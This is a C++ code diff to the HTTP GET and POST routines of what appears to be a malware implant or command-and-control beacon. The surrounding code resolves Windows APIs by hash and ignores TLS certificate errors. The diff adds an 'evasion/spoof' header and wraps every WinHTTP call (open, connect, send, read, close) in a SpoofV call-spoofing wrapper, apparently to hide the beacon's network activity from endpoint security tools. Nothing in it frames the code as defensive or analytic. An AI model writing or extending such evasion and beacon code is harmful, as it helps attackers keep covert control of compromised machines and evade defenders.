@@ -5,6 +5,7 @@
 #include "crt/Mystring.h"
 #include "api_resolver/resolver.h"
 #include "Utils/config.h"
+#include "evasion/spoof/spoof_beacon.h"
 #include <stdio.h>
 #ifndef SECURITY_FLAG_IGNORE_UNKNOWN_CA
 #define SECURITY_FLAG_IGNORE_UNKNOWN_CA        0x00000100
@@ -34,7 +35,7 @@ static PVOID EnsureModuleLoaded(DWORD moduleHash) {
         (pLoadLibraryW)GetExportByHash(k32, H_LOADLIBRARYW);
     if (!MyLoadLibraryW) return nullptr;
 
-    return (PVOID)MyLoadLibraryW(L"winhttp.dll");
+    return (PVOID)SpoofV(MyLoadLibraryW, L"winhttp.dll");
 }
 
 MyString HttpPost(const wchar_t* HOST, const wchar_t* path,
@@ -65,7 +66,8 @@ MyString HttpPost(const wchar_t* HOST, const wchar_t* path,
 
     const wchar_t* s_ua = USER_AGENT;
 
-    HINTERNET session = MyWinHttpOpen(
+    HINTERNET session = (HINTERNET)SpoofV(
+        MyWinHttpOpen,
         s_ua,
         WINHTTP_ACCESS_TYPE_NO_PROXY,
         WINHTTP_NO_PROXY_NAME,
@@ -78,23 +80,24 @@ MyString HttpPost(const wchar_t* HOST, const wchar_t* path,
                       SECURITY_FLAG_IGNORE_CERT_CN_INVALID |
                       SECURITY_FLAG_IGNORE_CERT_DATE_INVALID |
                       SECURITY_FLAG_IGNORE_CERT_WRONG_USAGE;
-        MyWinHttpSetOption(session, WINHTTP_OPTION_SECURITY_FLAGS, &flags, sizeof(flags));
+        (void)SpoofV(MyWinHttpSetOption, session, WINHTTP_OPTION_SECURITY_FLAGS, &flags, sizeof(flags));
     }
 
-    HINTERNET connect = MyWinHttpConnect(session, HOST, port, 0);
-    if (!connect) { MyWinHttpCloseHandle(session); return response; }
+    HINTERNET connect = (HINTERNET)SpoofV(MyWinHttpConnect, session, HOST, port, 0);
+    if (!connect) { (void)SpoofV(MyWinHttpCloseHandle, session); return response; }
 
     const wchar_t* s_post = L"POST";
 
     DWORD reqFlags = secure ? WINHTTP_FLAG_SECURE : 0;
-    HINTERNET request = MyWinHttpOpenRequest(
+    HINTERNET request = (HINTERNET)SpoofV(
+        MyWinHttpOpenRequest,
         connect, s_post, path, nullptr,
         WINHTTP_NO_REFERER,
         WINHTTP_DEFAULT_ACCEPT_TYPES,
         reqFlags);
     if (!request) {
-        MyWinHttpCloseHandle(connect);
-        MyWinHttpCloseHandle(session);
+        (void)SpoofV(MyWinHttpCloseHandle, connect);
+        (void)SpoofV(MyWinHttpCloseHandle, session);
         return response;
     }
 
@@ -103,41 +106,42 @@ MyString HttpPost(const wchar_t* HOST, const wchar_t* path,
                       SECURITY_FLAG_IGNORE_CERT_CN_INVALID |
                       SECURITY_FLAG_IGNORE_CERT_DATE_INVALID |
                       SECURITY_FLAG_IGNORE_CERT_WRONG_USAGE;
-        MyWinHttpSetOption(request, WINHTTP_OPTION_SECURITY_FLAGS, &flags, sizeof(flags));
+        (void)SpoofV(MyWinHttpSetOption, request, WINHTTP_OPTION_SECURITY_FLAGS, &flags, sizeof(flags));
     }
 
     const wchar_t* headers = L"Content-Type: text/html\r\n";
 
-    BOOL sent = MyWinHttpSendRequest(
+    BOOL sent = (BOOL)SpoofV(
+        MyWinHttpSendRequest,
         request, headers, (DWORD)-1L,
         (LPVOID)const_cast<char*>(data.c_str()), (DWORD)data.size(),
         (DWORD)data.size(), 0);
     if (!sent) {
-        MyWinHttpCloseHandle(request);
-        MyWinHttpCloseHandle(connect);
-        MyWinHttpCloseHandle(session);
+        (void)SpoofV(MyWinHttpCloseHandle, request);
+        (void)SpoofV(MyWinHttpCloseHandle, connect);
+        (void)SpoofV(MyWinHttpCloseHandle, session);
         return response;
     }
 
-    BOOL recvd = MyWinHttpReceiveResponse(request, nullptr);
+    BOOL recvd = (BOOL)SpoofV(MyWinHttpReceiveResponse, request, nullptr);
     if (!recvd) {
-        MyWinHttpCloseHandle(request);
-        MyWinHttpCloseHandle(connect);
-        MyWinHttpCloseHandle(session);
+        (void)SpoofV(MyWinHttpCloseHandle, request);
+        (void)SpoofV(MyWinHttpCloseHandle, connect);
+        (void)SpoofV(MyWinHttpCloseHandle, session);
         return response;
     }
 
     char buffer[4096];
     DWORD bytesRead = 0;
-    while (MyWinHttpReadData(request, buffer, sizeof(buffer), &bytesRead) && bytesRead > 0)
+    while ((BOOL)SpoofV(MyWinHttpReadData, request, buffer, sizeof(buffer), &bytesRead) && bytesRead > 0)
     {
         response.append(buffer, bytesRead);
         bytesRead = 0;
     }
 
-    MyWinHttpCloseHandle(request);
-    MyWinHttpCloseHandle(connect);
-    MyWinHttpCloseHandle(session);
+    (void)SpoofV(MyWinHttpCloseHandle, request);
+    (void)SpoofV(MyWinHttpCloseHandle, connect);
+    (void)SpoofV(MyWinHttpCloseHandle, session);
     return response;
 }
 
@@ -167,7 +171,8 @@ MyString HttpGet(const wchar_t* HOST, const wchar_t* path,
 
     const wchar_t* s_ua = USER_AGENT;
 
-    HINTERNET session = MyWinHttpOpen(
+    HINTERNET session = (HINTERNET)SpoofV(
+        MyWinHttpOpen,
         s_ua,
         WINHTTP_ACCESS_TYPE_NO_PROXY,
         WINHTTP_NO_PROXY_NAME,
@@ -180,23 +185,24 @@ MyString HttpGet(const wchar_t* HOST, const wchar_t* path,
                       SECURITY_FLAG_IGNORE_CERT_CN_INVALID |
                       SECURITY_FLAG_IGNORE_CERT_DATE_INVALID |
                       SECURITY_FLAG_IGNORE_CERT_WRONG_USAGE;
-        MyWinHttpSetOption(session, WINHTTP_OPTION_SECURITY_FLAGS, &flags, sizeof(flags));
+        (void)SpoofV(MyWinHttpSetOption, session, WINHTTP_OPTION_SECURITY_FLAGS, &flags, sizeof(flags));
     }
 
-    HINTERNET connect = MyWinHttpConnect(session, HOST, port, 0);
-    if (!connect) { MyWinHttpCloseHandle(session); return response; }
+    HINTERNET connect = (HINTERNET)SpoofV(MyWinHttpConnect, session, HOST, port, 0);
+    if (!connect) { (void)SpoofV(MyWinHttpCloseHandle, session); return response; }
 
     const wchar_t* s_get = L"GET";
 
     DWORD reqFlags = secure ? WINHTTP_FLAG_SECURE : 0;
-    HINTERNET request = MyWinHttpOpenRequest(
+    HINTERNET request = (HINTERNET)SpoofV(
+        MyWinHttpOpenRequest,
         connect, s_get, path, nullptr,
         WINHTTP_NO_REFERER,
         WINHTTP_DEFAULT_ACCEPT_TYPES,
         reqFlags);
     if (!request) {
-        MyWinHttpCloseHandle(connect);
-        MyWinHttpCloseHandle(session);
+        (void)SpoofV(MyWinHttpCloseHandle, connect);
+        (void)SpoofV(MyWinHttpCloseHandle, session);
         return response;
     }
 
@@ -205,25 +211,26 @@ MyString HttpGet(const wchar_t* HOST, const wchar_t* path,
                       SECURITY_FLAG_IGNORE_CERT_CN_INVALID |
                       SECURITY_FLAG_IGNORE_CERT_DATE_INVALID |
                       SECURITY_FLAG_IGNORE_CERT_WRONG_USAGE;
-        MyWinHttpSetOption(request, WINHTTP_OPTION_SECURITY_FLAGS, &flags, sizeof(flags));
+        (void)SpoofV(MyWinHttpSetOption, request, WINHTTP_OPTION_SECURITY_FLAGS, &flags, sizeof(flags));
     }
 
-    BOOL sent = MyWinHttpSendRequest(
+    BOOL sent = (BOOL)SpoofV(
+        MyWinHttpSendRequest,
         request, WINHTTP_NO_ADDITIONAL_HEADERS, 0,
         WINHTTP_NO_REQUEST_DATA, 0,
         0, 0);
     if (!sent) {
-        MyWinHttpCloseHandle(request);
-        MyWinHttpCloseHandle(connect);
-        MyWinHttpCloseHandle(session);
+        (void)SpoofV(MyWinHttpCloseHandle, request);
+        (void)SpoofV(MyWinHttpCloseHandle, connect);
+        (void)SpoofV(MyWinHttpCloseHandle, session);
         return response;
     }
 
-    BOOL recvd = MyWinHttpReceiveResponse(request, nullptr);
+    BOOL recvd = (BOOL)SpoofV(MyWinHttpReceiveResponse, request, nullptr);
     if (!recvd) {
-        MyWinHttpCloseHandle(request);
-        MyWinHttpCloseHandle(connect);
-        MyWinHttpCloseHandle(session);
+        (void)SpoofV(MyWinHttpCloseHandle, request);
+        (void)SpoofV(MyWinHttpCloseHandle, connect);
+        (void)SpoofV(MyWinHttpCloseHandle, session);
         return response;
     }
 
@@ -233,7 +240,8 @@ MyString HttpGet(const wchar_t* HOST, const wchar_t* path,
     {
         bytesRead = 0;
 
-        BOOL ok = MyWinHttpReadData(
+        BOOL ok = (BOOL)SpoofV(
+            MyWinHttpReadData,
             request,
             buffer,
             sizeof(buffer),
@@ -248,8 +256,8 @@ MyString HttpGet(const wchar_t* HOST, const wchar_t* path,
         response.append(buffer, bytesRead);
     }
 
-    MyWinHttpCloseHandle(request);
-    MyWinHttpCloseHandle(connect);
-    MyWinHttpCloseHandle(session);
+    (void)SpoofV(MyWinHttpCloseHandle, request);
+    (void)SpoofV(MyWinHttpCloseHandle, connect);
+    (void)SpoofV(MyWinHttpCloseHandle, session);
     return response;
 }
